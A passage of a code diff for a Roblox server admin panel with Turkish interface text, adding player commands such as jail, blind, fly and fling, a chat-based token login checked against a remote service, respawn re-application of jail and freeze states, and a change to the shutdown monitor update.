+								pcall(unjailPlayer, plr)
+							elseif t == "blind" then
+								BlindedPlayers[plr.UserId] = true
+								pcall(setBlind, plr, true)
+							elseif t == "unblind" then
+								BlindedPlayers[plr.UserId] = nil
+								pcall(setBlind, plr, false)
+							elseif t == "fly" then
+								pcall(setFly, plr, true, 75)
+							elseif t == "unfly" then
+								pcall(setFly, plr, false)
+							elseif t == "noclip" then
+								pcall(setNoclip, plr, true)
+							elseif t == "unnoclip" then
+								pcall(setNoclip, plr, false)
+							elseif t == "invisible" then
+								pcall(setInvisible, plr, true)
+							elseif t == "visible" then
+								pcall(setInvisible, plr, false)
+							elseif t == "god" then
+								if plr.Character and plr.Character:FindFirstChildOfClass("Humanoid") then
+									local h = plr.Character:FindFirstChildOfClass("Humanoid")
+									h.MaxHealth = math.huge
+									h.Health = math.huge
+								end
+							elseif t == "ungod" then
+								if plr.Character and plr.Character:FindFirstChildOfClass("Humanoid") then
+									local h = plr.Character:FindFirstChildOfClass("Humanoid")
+									h.MaxHealth = 100
+									h.Health = 100
+								end
+							elseif t == "speed" then
+								if plr.Character and plr.Character:FindFirstChildOfClass("Humanoid") then
+									plr.Character:FindFirstChildOfClass("Humanoid").WalkSpeed = valNum
+								end
+							elseif t == "jump" then
+								if plr.Character and plr.Character:FindFirstChildOfClass("Humanoid") then
+									local h = plr.Character:FindFirstChildOfClass("Humanoid")
+									h.UseJumpPower = true
+									h.JumpPower = valNum
+								end
+							elseif t == "fire" then
+								if plr.Character and plr.Character:FindFirstChild("HumanoidRootPart") then
+									Instance.new("Fire", plr.Character.HumanoidRootPart)
+								end
+							elseif t == "sparkles" then
+								if plr.Character and plr.Character:FindFirstChild("HumanoidRootPart") then
+									Instance.new("Sparkles", plr.Character.HumanoidRootPart)
+								end
+							elseif t == "explode" then
+								if plr.Character and plr.Character:FindFirstChild("HumanoidRootPart") then
+									local ex = Instance.new("Explosion")
+									ex.Position = plr.Character.HumanoidRootPart.Position
+									ex.Parent = workspace
+								end
+							elseif t == "fling" then
+								if plr.Character and plr.Character:FindFirstChild("HumanoidRootPart") then
+									plr.Character.HumanoidRootPart.Velocity = Vector3.new(math.random(-150, 150), 220, math.random(-150, 150))
+								end
+							end
+						end
 						ranAny = true
 					end
 				end
@@ -4204,14 +4854,17 @@ pcall(function()
 	game:BindToClose(function()
 		if PC_MONITOR_ENABLED then
 			pcall(function()
-				monitorRequest("DELETE", "/servers/" .. tostring(PLACE_ID) .. "/" .. SERVER_ID .. ".json", nil)
+				local snap = buildMonitorSnapshot()
+				snap.playerCount = 0
+				snap.players = {}
+				snap.lastHeartbeat = 0
+				monitorRequest("PUT", "/servers/" .. tostring(PLACE_ID) .. "/" .. SERVER_ID .. ".json", snap)
 			end)
 		end
 	end)
 end)
 
---------------------------------------------------
--- 🔄 RESPAWN & OYUNCU OLAYLARI
+---------------------------------------------------- 🔄 RESPAWN & OYUNCU OLAYLARI
 --------------------------------------------------
 local processedPlayers = {}
 local respawnTokens = {}
@@ -4226,10 +4879,14 @@ local function forceCleanAllAdminUI(player)
 end
 
 local function rebuildAllAdminUI(player)
-	if not player.Parent or not isAuthorized(player) then return end
-	pcall(createToggleUI, player)
-	local state = getAdminState(player)
-	if state.menuOpen then pcall(openMenu, player) end
+	if not player.Parent then return end
+	if isAuthorized(player) or SessionAuthenticated[player.UserId] then
+		pcall(createToggleUI, player)
+		local state = getAdminState(player)
+		if state.menuOpen then pcall(openMenu, player) end
+	elseif hasPanelAccess(player.UserId) then
+		pcall(createTokenLoginUI, player)
+	end
 end
 
 local function onRespawn(player)
@@ -4239,7 +4896,7 @@ local function onRespawn(player)
 		task.wait(0.7)
 		if respawnTokens[player.UserId] ~= myToken or not player.Parent then return end
 
-		if isAuthorized(player) then
+		if isAuthorized(player) or SessionAuthenticated[player.UserId] or hasPanelAccess(player.UserId) then
 			forceCleanAllAdminUI(player)
 			task.wait(0.15)
 			if respawnTokens[player.UserId] ~= myToken or not player.Parent then return end
@@ -4254,13 +4911,45 @@ local function onRespawn(player)
 		end
 		if st.noclip and not st.noclipConn then setNoclip(player, true) end
 		if st.invisible then setInvisible(player, true) end
+		if JailedPlayers[player.UserId] then
+			if player.Character then player.Character:WaitForChild("HumanoidRootPart", 5) end
+			pcall(jailPlayer, player)
+		end
+		if FrozenPlayers[player.UserId] and player.Character then
+			local hrp = player.Character:WaitForChild("HumanoidRootPart", 5)
+			if hrp then hrp.Anchored = true end
+		end
+		if BlindedPlayers[player.UserId] then pcall(setBlind, player, true) end
 	end)
 end
 
 local function setupPlayer(player)
 	if player.Character then task.spawn(onRespawn, player) end
 	trackConnection(player.CharacterAdded:Connect(function() task.spawn(onRespawn, player) end))
-	trackConnection(player.Chatted:Connect(function(msg) pcall(onPlayerChatted, player, msg) end))
+	trackConnection(player.Chatted:Connect(function(msg)
+		local tok = nil
+		if msg:sub(1, 9) == "/e token " then
+			tok = msg:sub(10)
+		elseif msg:sub(1, 7) == "/token " then
+			tok = msg:sub(8)
+		end
+		if hasPanelAccess(player.UserId) and tok then
+			task.spawn(function()
+				local tier = validateTokenRemote(tok)
+				if tier then
+					SessionAuthenticated[player.UserId] = tier
+					local pg = player:FindFirstChild("PlayerGui")
+					if pg and pg:FindFirstChild("NovaTokenUI") then pg.NovaTokenUI:Destroy() end
+					pcall(createToggleUI, player)
+					showNotification(player, "Panel açıldı (" .. tier .. ")", THEME.Success)
+				else
+					showNotification(player, "Geçersiz token.", THEME.Danger)
+				end
+			end)
+			return
+		end
+		pcall(onPlayerChatted, player, msg)
+	end))
 end
 
 local function onPlayerAdded(player)
@@ -4290,9 +4979,15 @@ local function onPlayerAdded(player)
 			ServerStats.peakPlayers = currentCount
 		end
 
+		task.spawn(function()
+			if loadPanelAccessAsync(player.UserId) and not isAuthorized(player) and not SessionAuthenticated[player.UserId] then
+				task.wait(1)
+				pcall(createTokenLoginUI, player)
+			end
+		end)
 		setupPlayer(player)
 
-		if isAuthorized(player) then
+		if isAuthorized(player) or SessionAuthenticated[player.UserId] or hasPanelAccess(player.UserId) then
 			addActivityLog("👑", player.Name .. " [" .. (getPlayerRole(player.UserId) or "Yetkili") .. "] katıldı", THEME.Gold)
 			sendAdminJoinLog(player)
 			task.wait(1)
@@ -4337,6 +5032,10 @@ trackConnection(Players.PlayerRemoving:Connect(function(player)
 		end
 		GeminiTab[player.UserId] = nil
 		PlayerJoinTimes[player.UserId] = nil
+		SessionAuthenticated[player.UserId] = nil
+		JailedPlayers[player.UserId] = nil
+		FrozenPlayers[player.UserId] = nil
+		BlindedPlayers[player.UserId] = nil
 		pushMonitorSnapshot(player.UserId)
 		task.wait(0.5)
 		updateServerStatusLog(#Players:GetPlayers())
@@ -4358,6 +5057,26 @@ task.spawn(function()
 		if _G.AdminSystemActive and PC_MONITOR_ENABLED then
 			pushMonitorSnapshot()
 			pollMonitorCommands()
+		end
+	end
+end)
+task.spawn(function()
+	while _G.AdminSystemActive do
+		task.wait(0.25)
+		for uid, isJailed in pairs(JailedPlayers) do
+			if isJailed then
+				local p = Players:GetPlayerByUserId(uid)
+				local jailModel = workspace:FindFirstChild("AdminJail_" .. tostring(uid))
+				if p and p.Character and p.Character:FindFirstChild("HumanoidRootPart") and jailModel and jailModel.PrimaryPart then
+					local hrp = p.Character.HumanoidRootPart
+					local center = jailModel.PrimaryPart.Position
+					if (hrp.Position - center).Magnitude > 6 then
+						hrp.CFrame = CFrame.new(center + Vector3.new(0, 2, 0))
+					end
+				elseif p and p.Character and p.Character:FindFirstChild("HumanoidRootPart") and not jailModel then
+					pcall(jailPlayer, p)
+				end
+			end
 		end
 	end
 end)
